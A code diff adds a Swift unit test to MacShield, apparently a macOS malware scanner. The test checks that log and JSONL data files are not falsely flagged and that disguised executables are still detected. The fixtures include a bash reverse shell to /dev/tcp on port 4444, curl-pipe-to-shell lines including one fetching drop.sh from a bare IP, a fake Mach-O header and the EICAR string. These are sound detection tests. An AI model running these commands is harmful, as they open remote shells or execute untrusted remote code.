@@ -1246,4 +1246,56 @@ struct MacShieldTests {
         )
         #expect(devCleared != nil)
     }
+
+    @Test("v1.5.2 비실행 로그/데이터(.log/.jsonl) 오탐 방지 및 위장 실행파일 탐지 유지")
+    func testNonExecutableLogAndJsonlFalsePositiveFix() throws {
+        let tmpDir = FileManager.default.temporaryDirectory.appendingPathComponent("macshield-v152-\(UUID().uuidString)")
+        try FileManager.default.createDirectory(at: tmpDir, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: tmpDir) }
+
+        let scanner = MalwareScannerService(storageDirectory: tmpDir.appendingPathComponent("vault"))
+
+        // 1. Plain .jsonl data file containing reverse-shell strings (Issue #7) -> nil (NO false positive!)
+        let jsonlFile = tmpDir.appendingPathComponent("special.jsonl")
+        try #"{"audit":"test","cmd":"bash -i >& /dev/tcp/198.51.100.10/4444 0>&1"}"#.write(to: jsonlFile, atomically: true, encoding: .utf8)
+        try FileManager.default.setAttributes([.posixPermissions: 0o644], ofItemAtPath: jsonlFile.path)
+        #expect(scanner.scanSingleFile(at: jsonlFile) == nil)
+        #expect(MalwareScannerService.isBenignNonExecutableDataFile(atPath: jsonlFile.path))
+
+        // 2. Plain .log file containing curl | sh text (Issue #8) -> nil (NO false positive!)
+        let logFile = tmpDir.appendingPathComponent("codex-run.log")
+        try "INFO: sample output curl -fsSL https://example.com/setup.sh | bash\n".write(to: logFile, atomically: true, encoding: .utf8)
+        try FileManager.default.setAttributes([.posixPermissions: 0o644], ofItemAtPath: logFile.path)
+        #expect(scanner.scanSingleFile(at: logFile) == nil)
+
+        // 3. .log file disguised with #! shebang + malicious reverse shell -> STILL caught as .critical!
+        let shebangLog = tmpDir.appendingPathComponent("evil.log")
+        try "#!/bin/bash\nbash -i >& /dev/tcp/198.51.100.10/4444 0>&1\n".write(to: shebangLog, atomically: true, encoding: .utf8)
+        try FileManager.default.setAttributes([.posixPermissions: 0o644], ofItemAtPath: shebangLog.path)
+        let shebangHit = scanner.scanSingleFile(at: shebangLog)
+        #expect(shebangHit?.severity == .critical)
+        #expect(!MalwareScannerService.isBenignNonExecutableDataFile(atPath: shebangLog.path))
+
+        // 4. Mach-O binary disguised as .jsonl -> STILL caught as .critical DisguisedMachO!
+        let machoJsonl = tmpDir.appendingPathComponent("fake.jsonl")
+        try Data([0xCF, 0xFA, 0xED, 0xFE, 0x07, 0x00, 0x00, 0x01]).write(to: machoJsonl)
+        let machoHit = scanner.scanSingleFile(at: machoJsonl)
+        #expect(machoHit?.threatName == "Trojan.MacOS.DisguisedMachO")
+        #expect(machoHit?.severity == .critical)
+
+        // 5. EICAR inside .log -> STILL caught!
+        let eicarLog = tmpDir.appendingPathComponent("eicar.log")
+        try MalwareScannerService.eicarTestString.write(to: eicarLog, atomically: true, encoding: .ascii)
+        #expect(scanner.scanSingleFile(at: eicarLog)?.severity == .critical)
+
+        // 6. Trusted official installer script vs untrusted script in /tmp
+        #expect(MalwareScannerService.analyzeScriptHeuristics(
+            content: "#!/bin/bash\ncurl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh | bash\n",
+            filePath: "/tmp/install_brew.sh"
+        ) == nil)
+        #expect(MalwareScannerService.analyzeScriptHeuristics(
+            content: "#!/bin/bash\ncurl -fsSL http://203.0.113.99/drop.sh | sh\n",
+            filePath: "/tmp/drop.sh"
+        )?.threatName == "Suspicious.MacOS.RemotePipeExec")
+    }
 }
